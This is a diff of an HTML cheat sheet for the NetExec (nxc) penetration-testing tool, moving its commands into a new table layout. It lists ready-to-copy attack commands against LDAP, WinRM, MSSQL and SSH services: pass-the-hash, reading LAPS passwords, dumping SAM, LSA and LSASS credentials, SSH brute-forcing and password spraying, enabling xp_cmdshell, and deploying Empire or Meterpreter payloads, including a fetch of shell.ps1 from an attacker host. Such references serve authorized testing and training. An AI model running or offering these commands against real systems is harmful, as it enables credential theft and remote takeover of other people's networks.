-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M user-desc</td><td class="desc">Enumerate user description fields</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M whoami</td><td class="desc">Current user context and privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M entry-id</td><td class="desc">Find Entra ID (Azure AD Connect) servers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap 192.168.1.10 -u user -p pass -M bad_successor</td><td class="desc">Check for BadSuccessor vulnerability (DMSA)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M adcs</td><td class="desc">Find ADCS/PKI infrastructure</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M daclread -o TARGET=targetuser</td><td class="desc">Read DACLs on AD objects</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M enum_trusts</td><td class="desc">Enumerate domain trust relationships</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M find-computer -o HOST=*server*</td><td class="desc">Find computers by name pattern</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M get-desc-users</td><td class="desc">Get user description fields (often contain passwords)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M get-network</td><td class="desc">Enumerate DNS records and IP ranges via LDAP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M get-unixUserPassword</td><td class="desc">Find accounts with unixUserPassword attribute</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M get-userPassword</td><td class="desc">Find accounts with userPassword attribute</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M groupmembership -o USER=targetuser</td><td class="desc">Get all groups user belongs to</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M laps</td><td class="desc">Read LAPS passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M ldap-checker</td><td class="desc">Check LDAP signing and channel binding requirements</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M maq</td><td class="desc">Get MachineAccountQuota (default=10)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M obsolete</td><td class="desc">Find obsolete/legacy OS versions</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M pre2k</td><td class="desc">Find pre-Windows 2000 compatible machine accounts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M pso</td><td class="desc">Enumerate Fine-Grained Password Policies (PSO)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M sccm</td><td class="desc">Enumerate SCCM/MECM infrastructure via LDAP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M subnets</td><td class="desc">Enumerate AD Sites and Subnets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M user-desc</td><td class="desc">Enumerate user description fields</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M whoami</td><td class="desc">Current user context and privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M entry-id</td><td class="desc">Find Entra ID (Azure AD Connect) servers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap 192.168.1.10</td><td class="cmd">-u user -p pass -M bad_successor</td><td class="desc">Check for BadSuccessor vulnerability (DMSA)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /ldap -->
@@ -382,29 +383,29 @@
 
 <h2>Auth &amp; Access Check</h2>
 <table>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass'</td><td class="desc">Test WinRM access (Pwn3d! = admin)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' -d DOMAIN</td><td class="desc">Domain auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --laps</td><td class="desc">Auth using LAPS password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --port 5986</td><td class="desc">WinRM over HTTPS (port 5986)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --check-proto https</td><td class="desc">Test HTTPS protocol only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --http-timeout 15</td><td class="desc">Set HTTP timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass'</td><td class="desc">Test WinRM access (Pwn3d! = admin)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -d DOMAIN</td><td class="desc">Domain auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --laps</td><td class="desc">Auth using LAPS password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --port 5986</td><td class="desc">WinRM over HTTPS (port 5986)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --check-proto https</td><td class="desc">Test HTTPS protocol only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --http-timeout 15</td><td class="desc">Set HTTP timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Command Execution</h2>
 <table>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' -x "whoami"</td><td class="desc">Execute command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' -X '$PSVersionTable'</td><td class="desc">Execute PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --no-output -x "command"</td><td class="desc">Execute without output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -x "whoami"</td><td class="desc">Execute command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -X '$PSVersionTable'</td><td class="desc">Execute PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --no-output -x "command"</td><td class="desc">Execute without output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Credential Dumping</h2>
 <table>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --sam</td><td class="desc">Dump SAM via WinRM</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --lsa</td><td class="desc">Dump LSA via WinRM</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --dump-method cmd</td><td class="desc">Dump using cmd method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc winrm 192.168.1.10 -u admin -p 'Pass' --dump-method powershell</td><td class="desc">Dump using PowerShell method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --sam</td><td class="desc">Dump SAM via WinRM</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --lsa</td><td class="desc">Dump LSA via WinRM</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --dump-method cmd</td><td class="desc">Dump using cmd method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc winrm 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --dump-method powershell</td><td class="desc">Dump using PowerShell method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /winrm -->
@@ -417,43 +418,43 @@
 
 <h2>Auth &amp; Queries</h2>
 <table>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass'</td><td class="desc">SQL auth login</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p 'Pass' -d DOMAIN</td><td class="desc">Windows auth via domain</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p 'Pass' --local-auth</td><td class="desc">Windows auth — local machine</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -H NTHASH -d DOMAIN</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p 'Pass' -d DOMAIN -k</td><td class="desc">Kerberos auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' --port 1434</td><td class="desc">Non-default port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -q "SELECT @@version"</td><td class="desc">SQL query</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -q "SELECT name FROM sys.databases"</td><td class="desc">List databases</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -q "SELECT name FROM sys.server_principals"</td><td class="desc">List SQL logins/principals</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass'</td><td class="desc">SQL auth login</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p 'Pass' -d DOMAIN</td><td class="desc">Windows auth via domain</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p 'Pass' --local-auth</td><td class="desc">Windows auth — local machine</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -H NTHASH -d DOMAIN</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p 'Pass' -d DOMAIN -k</td><td class="desc">Kerberos auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' --port 1434</td><td class="desc">Non-default port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -q "SELECT @@version"</td><td class="desc">SQL query</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -q "SELECT name FROM sys.databases"</td><td class="desc">List databases</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -q "SELECT name FROM sys.server_principals"</td><td class="desc">List SQL logins/principals</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Command Execution &amp; Files</h2>
 <table>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -x "whoami"</td><td class="desc">Execute OS command via xp_cmdshell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -X 'Get-Host'</td><td class="desc">Execute PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -X 'cmd' --force-ps32</td><td class="desc">Force 32-bit PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' -X 'cmd' --obfs</td><td class="desc">Obfuscated PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' --put-file local.txt C:\Temp\remote.txt</td><td class="desc">Upload file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' --get-file C:\Temp\file.txt ./local.txt</td><td class="desc">Download file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p 'Pass' --rid-brute</td><td class="desc">RID brute-force user enumeration</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -x "whoami"</td><td class="desc">Execute OS command via xp_cmdshell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -X 'Get-Host'</td><td class="desc">Execute PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -X 'cmd' --force-ps32</td><td class="desc">Force 32-bit PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' -X 'cmd' --obfs</td><td class="desc">Obfuscated PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' --put-file local.txt C:\Temp\remote.txt</td><td class="desc">Upload file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' --get-file C:\Temp\file.txt ./local.txt</td><td class="desc">Download file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p 'Pass' --rid-brute</td><td class="desc">RID brute-force user enumeration</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>MSSQL Modules</h2>
 <table>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M enum_impersonate</td><td class="desc">Find EXECUTE AS impersonation privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M enum_logins</td><td class="desc">Enumerate SQL server logins</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p pass -M enum_links</td><td class="desc">Enumerate linked SQL servers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M exec_on_link -o LINK=linked_server CMD="whoami"</td><td class="desc">Execute command on linked server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M link_enable_xp -o LINK=linked_server</td><td class="desc">Enable xp_cmdshell on linked server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M link_xpcmd -o LINK=linked_server CMD="whoami"</td><td class="desc">Run xp_cmdshell on linked server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M mssql_coerce -o SQL="SELECT 1"</td><td class="desc">Execute arbitrary SQL statement</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u user -p pass -M mssql_priv</td><td class="desc">Enumerate and exploit MSSQL server privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p pass -M nanodump</td><td class="desc">Dump LSASS via nanodump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p pass -M empire_exec -o LISTENER=NXCTest</td><td class="desc">Deploy Empire agent</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p pass -M met_inject -o LHOST=10.10.10.99 LPORT=4444</td><td class="desc">Inject Meterpreter</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p pass -M web_delivery -o URL=http://10.10.10.99/shell.ps1</td><td class="desc">Metasploit web_delivery</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql 192.168.1.10 -u sa -p pass -M test_connection</td><td class="desc">Test MSSQL connectivity</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M enum_impersonate</td><td class="desc">Find EXECUTE AS impersonation privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M enum_logins</td><td class="desc">Enumerate SQL server logins</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p pass -M enum_links</td><td class="desc">Enumerate linked SQL servers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M exec_on_link -o LINK=linked_server CMD="whoami"</td><td class="desc">Execute command on linked server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M link_enable_xp -o LINK=linked_server</td><td class="desc">Enable xp_cmdshell on linked server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M link_xpcmd -o LINK=linked_server CMD="whoami"</td><td class="desc">Run xp_cmdshell on linked server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M mssql_coerce -o SQL="SELECT 1"</td><td class="desc">Execute arbitrary SQL statement</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u user -p pass -M mssql_priv</td><td class="desc">Enumerate and exploit MSSQL server privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p pass -M nanodump</td><td class="desc">Dump LSASS via nanodump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p pass -M empire_exec -o LISTENER=NXCTest</td><td class="desc">Deploy Empire agent</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p pass -M met_inject -o LHOST=10.10.10.99 LPORT=4444</td><td class="desc">Inject Meterpreter</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p pass -M web_delivery -o URL=http://10.10.10.99/shell.ps1</td><td class="desc">Metasploit web_delivery</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql 192.168.1.10</td><td class="cmd">-u sa -p pass -M test_connection</td><td class="desc">Test MSSQL connectivity</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /mssql -->
@@ -466,30 +467,30 @@
 
 <h2>Auth</h2>
 <table>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass'</td><td class="desc">Password auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root --key-file id_rsa</td><td class="desc">Key-based auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root --key-file id_rsa -p 'passphrase'</td><td class="desc">Key with passphrase</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u users.txt -p passwords.txt</td><td class="desc">Brute-force with user/password lists</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' --port 2222</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' --ssh-timeout 20</td><td class="desc">SSH connection timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh targets.txt -u user -p 'pass' --continue-on-success</td><td class="desc">Password spray</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass'</td><td class="desc">Password auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root --key-file id_rsa</td><td class="desc">Key-based auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root --key-file id_rsa -p 'passphrase'</td><td class="desc">Key with passphrase</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u users.txt -p passwords.txt</td><td class="desc">Brute-force with user/password lists</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' --port 2222</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' --ssh-timeout 20</td><td class="desc">SSH connection timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh targets.txt</td><td class="cmd">-u user -p 'pass' --continue-on-success</td><td class="desc">Password spray</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Command Execution &amp; Files</h2>
 <table>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' -x "id"</td><td class="desc">Execute command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
